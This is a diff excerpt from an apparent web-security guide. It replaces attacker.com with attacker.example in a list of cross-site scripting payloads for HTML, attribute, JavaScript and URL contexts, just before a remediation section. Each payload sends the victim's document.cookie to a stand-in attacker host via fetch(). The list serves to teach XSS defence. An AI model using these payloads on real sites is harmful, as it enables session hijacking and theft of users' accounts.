@@ -643,19 +643,19 @@ flowchart TD
 
 ```
 # HTML Context
-<script>fetch('https://attacker.com/'+document.cookie)</script>
-<img src=x onerror=fetch('https://attacker.com/'+document.cookie)>
+<script>fetch('https://attacker.example/'+document.cookie)</script>
+<img src=x onerror=fetch('https://attacker.example/'+document.cookie)>
 
 # Attribute Context
-" autofocus onfocus=fetch('https://attacker.com/'+document.cookie) x="
-' autofocus onfocus=fetch('https://attacker.com/'+document.cookie) x='
+" autofocus onfocus=fetch('https://attacker.example/'+document.cookie) x="
+' autofocus onfocus=fetch('https://attacker.example/'+document.cookie) x='
 
 # JavaScript Context
-';fetch('https://attacker.com/'+document.cookie);//
-\';fetch('https://attacker.com/'+document.cookie);//
+';fetch('https://attacker.example/'+document.cookie);//
+\';fetch('https://attacker.example/'+document.cookie);//
 
 # URL Context
-javascript:fetch('https://attacker.com/'+document.cookie)
+javascript:fetch('https://attacker.example/'+document.cookie)
 ```
 
 ## Remediation Recommendations
